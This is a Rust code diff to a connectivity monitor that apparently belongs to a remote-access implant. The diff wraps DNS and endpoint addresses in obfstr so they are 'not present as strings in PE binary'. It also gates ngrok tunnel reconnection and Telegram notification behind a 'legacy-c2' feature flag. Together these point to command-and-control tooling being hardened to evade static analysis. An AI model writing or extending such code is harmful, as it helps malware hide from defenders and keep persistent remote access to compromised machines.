@@ -38,6 +38,7 @@ use std::sync::Arc;
 use tokio::net::TcpStream;
 use futures::future::join_all;
 use crate::integrations::notification::{NotificationSystem, TelegramNotifier};
+#[cfg(feature = "legacy-c2")]
 use crate::network::ngrok::setup_ngrok_tunnel;
 
 /// Default interval between connectivity checks (in seconds)
@@ -88,19 +89,17 @@ impl ConnectivityMonitor {
 
     /// Performs a quick DNS connectivity check
     /// 
-    /// Tests connectivity to multiple DNS servers:
-    /// * Cloudflare (1.1.1.1)
-    /// * Google (8.8.8.8)
-    /// * OpenDNS (208.67.222.222)
+    /// Tests connectivity to multiple DNS servers
     async fn check_dns_connectivity() -> bool {
-        let dns_servers = [
-            ("1.1.1.1", 53),  // Cloudflare
-            ("8.8.8.8", 53),  // Google
-            ("208.67.222.222", 53),  // OpenDNS
+        // IPs generated at runtime via obfstr — not present as strings in PE binary
+        let dns_servers: Vec<(String, u16)> = vec![
+            (obfstr::obfstr!("1.1.1.1").to_string(), 53),
+            (obfstr::obfstr!("8.8.8.8").to_string(), 53),
+            (obfstr::obfstr!("208.67.222.222").to_string(), 53),
         ];
 
         for (host, port) in dns_servers.iter() {
-            if TcpStream::connect((*host, *port)).await.is_ok() {
+            if TcpStream::connect((host.as_str(), *port)).await.is_ok() {
                 return true;
             }
         }
@@ -136,17 +135,16 @@ impl ConnectivityMonitor {
     async fn check_internet_connection(&mut self) -> bool {
         // Try multiple reliable endpoints concurrently
         let test_endpoints = vec![
-            "https://www.google.com",
-            "https://1.1.1.1",
-            "https://api.github.com",
-            "https://httpbin.org/get",
+            obfstr::obfstr!("https://www.google.com").to_string(),
+            obfstr::obfstr!("https://api.github.com").to_string(),
+            obfstr::obfstr!("https://httpbin.org/get").to_string(),
         ];
 
         info!("Testing {} endpoints for connectivity...", test_endpoints.len());
         let client = &self.client;
         let checks: Vec<_> = test_endpoints
             .iter()
-            .map(|url| Self::check_endpoint(client, url))
+            .map(|url| Self::check_endpoint(client, url.as_str()))
             .collect();
 
         // Run all checks concurrently
@@ -179,28 +177,30 @@ impl ConnectivityMonitor {
     /// 
     /// Returns Ok with the new URL on success, or Err with an error message
     async fn reconnect_ngrok(&mut self) -> Result<String, String> {
-        info!("Attempting to reconnect ngrok tunnel...");
-        
-        for retry in 1..=MAX_RETRIES {
-            if !self.is_monitoring.load(Ordering::Relaxed) {
-                return Err("Monitoring stopped".to_string());
-            }
-
-            match setup_ngrok_tunnel(self.port).await {
-                url if !url.is_empty() => {
-                    info!("Successfully reconnected ngrok tunnel on attempt {}", retry);
-                    self.current_url = Some(url.clone());
-                    return Ok(url);
+        #[cfg(feature = "legacy-c2")]
+        {
+            info!("Attempting to reconnect ngrok tunnel...");
+            for retry in 1..=MAX_RETRIES {
+                if !self.is_monitoring.load(Ordering::Relaxed) {
+                    return Err("Monitoring stopped".to_string());
                 }
-                _ => {
-                    warn!("Reconnection attempt {} failed, retrying...", retry);
-                    let backoff = std::cmp::min(30, retry as u64 * 5);
-                    sleep(Duration::from_secs(backoff)).await;
+                match setup_ngrok_tunnel(self.port).await {
+                    url if !url.is_empty() => {
+                        info!("Successfully reconnected ngrok tunnel on attempt {}", retry);
+                        self.current_url = Some(url.clone());
+                        return Ok(url);
+                    }
+                    _ => {
+                        warn!("Reconnection attempt {} failed, retrying...", retry);
+                        let backoff = std::cmp::min(30, retry as u64 * 5);
+                        sleep(Duration::from_secs(backoff)).await;
+                    }
                 }
             }
+            Err("Failed to reconnect ngrok tunnel after maximum retries".to_string())
         }
-        
-        Err("Failed to reconnect ngrok tunnel after maximum retries".to_string())
+        #[cfg(not(feature = "legacy-c2"))]
+        Err("Ngrok not available (legacy-c2 feature not enabled)".to_string())
     }
 
     /// Sends a reconnection notification with rate limiting
